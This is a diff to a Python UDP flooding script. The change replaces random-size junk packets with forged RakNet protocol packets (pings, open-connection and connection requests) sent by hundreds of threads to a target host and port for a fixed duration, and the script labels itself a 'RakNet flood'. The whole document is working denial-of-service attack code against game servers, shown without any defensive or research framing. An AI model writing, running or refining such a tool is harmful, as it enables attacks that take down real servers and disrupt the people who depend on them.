@@ -5,29 +5,76 @@ PORT     = 13162
 DURATION = 340
 THREADS  = 800
 
-MAGIC = bytes.fromhex("452ab70f")
+# RakNet magic
+RAKNET_MAGIC = bytes([
+    0x00, 0xff, 0xff, 0x00,
+    0xfe, 0xfe, 0xfe, 0xfe,
+    0xfd, 0xfd, 0xfd, 0xfd,
+    0x12, 0x34, 0x56, 0x78
+])
 
-# max UDP payload = 65507 bytes
-# mix of big packets for bandwidth + small for pps
-SIZES = [
-    65507, 65507, 65507,   # max size — bandwidth killer
-    32768, 32768,           # 32KB
-    16384, 16384,           # 16KB
-    8192,  8192,            # 8KB
-    4096,                   # 4KB
-    1400,                   # MTU edge
-    512, 256, 128,          # medium
-    9, 20, 34, 66, 125      # original small ones
+def build_unconnected_ping():
+    # ID_UNCONNECTED_PING = 0x01
+    pkt  = b'\x01'
+    pkt += struct.pack('>Q', int(time.time() * 1000) & 0xFFFFFFFFFFFFFFFF)
+    pkt += RAKNET_MAGIC
+    pkt += struct.pack('>Q', random.randint(0, 0xFFFFFFFFFFFFFFFF))
+    return pkt
+
+def build_unconnected_ping2():
+    # ID_UNCONNECTED_PING_OPEN_CONNECTIONS = 0x02
+    pkt  = b'\x02'
+    pkt += struct.pack('>Q', int(time.time() * 1000) & 0xFFFFFFFFFFFFFFFF)
+    pkt += RAKNET_MAGIC
+    pkt += struct.pack('>Q', random.randint(0, 0xFFFFFFFFFFFFFFFF))
+    return pkt
+
+def build_open_connection_req1():
+    # ID_OPEN_CONNECTION_REQUEST_1 = 0x05
+    mtu_sizes = [1492, 1200, 576]
+    mtu = random.choice(mtu_sizes)
+    pkt  = b'\x05'
+    pkt += RAKNET_MAGIC
+    pkt += b'\x0b'                          # raknet protocol version
+    pkt += b'\x00' * (mtu - len(pkt) - 4)  # padding to MTU
+    return pkt
+
+def build_open_connection_req2():
+    # ID_OPEN_CONNECTION_REQUEST_2 = 0x07
+    pkt  = b'\x07'
+    pkt += RAKNET_MAGIC
+    # server address
+    pkt += b'\x04'                                          # IPv4
+    pkt += socket.inet_aton(TARGET)
+    pkt += struct.pack('>H', PORT)
+    pkt += struct.pack('>H', random.choice([1492, 1200]))   # MTU
+    pkt += struct.pack('>Q', random.randint(0, 0xFFFFFFFFFFFFFFFF))  # client GUID
+    return pkt
+
+def build_connection_request():
+    # ID_CONNECTION_REQUEST = 0x09
+    pkt  = b'\x09'
+    pkt += struct.pack('>Q', random.randint(0, 0xFFFFFFFFFFFFFFFF))  # client GUID
+    pkt += struct.pack('>Q', int(time.time() * 1000) & 0xFFFFFFFFFFFFFFFF)
+    pkt += b'\x00'   # no security
+    return pkt
+
+# prebake all packet types
+BUILDERS = [
+    build_unconnected_ping,
+    build_unconnected_ping2,
+    build_open_connection_req1,
+    build_open_connection_req2,
+    build_connection_request,
 ]
 
 PKTS = []
-for _ in range(5000):
-    sz   = random.choice(SIZES)
-    seq  = struct.pack('>I', random.randint(0, 0xFFFFFF))
-    # fill rest with random bytes up to sz
-    body = os.urandom(max(0, sz - 8))
-    pkt  = MAGIC + seq + body
-    PKTS.append(pkt)
+for _ in range(10000):
+    builder = random.choice(BUILDERS)
+    try:
+        PKTS.append(builder())
+    except:
+        PKTS.append(build_unconnected_ping())
 
 sent = 0
 lock = threading.Lock()
@@ -36,8 +83,7 @@ stop = threading.Event()
 def flood(tid):
     global sent
     sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-    # max send buffer — 64MB
-    sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 64 * 1024 * 1024)
+    sock.setsockopt(socket.SOL_SOCKET, socket.SO_SNDBUF, 8 * 1024 * 1024)
     sock.setblocking(False)
     sock.connect((TARGET, PORT))
 
@@ -67,13 +113,10 @@ def stats():
         cur     = sent
         elapsed = time.time() - start
         pps     = (cur - prev) / 10
-        # bandwidth estimate
-        avg_sz  = sum(SIZES) / len(SIZES)
-        mbps    = (pps * avg_sz * 8) / 1_000_000
         prev    = cur
-        print(f"[*] {elapsed:.0f}s | {cur:,} pkts | {pps:,.0f} pps | ~{mbps:.1f} Mbps", flush=True)
+        print(f"[*] {elapsed:.0f}s | {cur:,} pkts | {pps:,.0f} pps", flush=True)
 
-print(f"[*] {TARGET}:{PORT} | {DURATION}s | {THREADS} threads | max packet: 65507B", flush=True)
+print(f"[*] RakNet flood | {TARGET}:{PORT} | {THREADS} threads | {DURATION}s", flush=True)
 
 threading.Thread(target=stats, daemon=True).start()
 
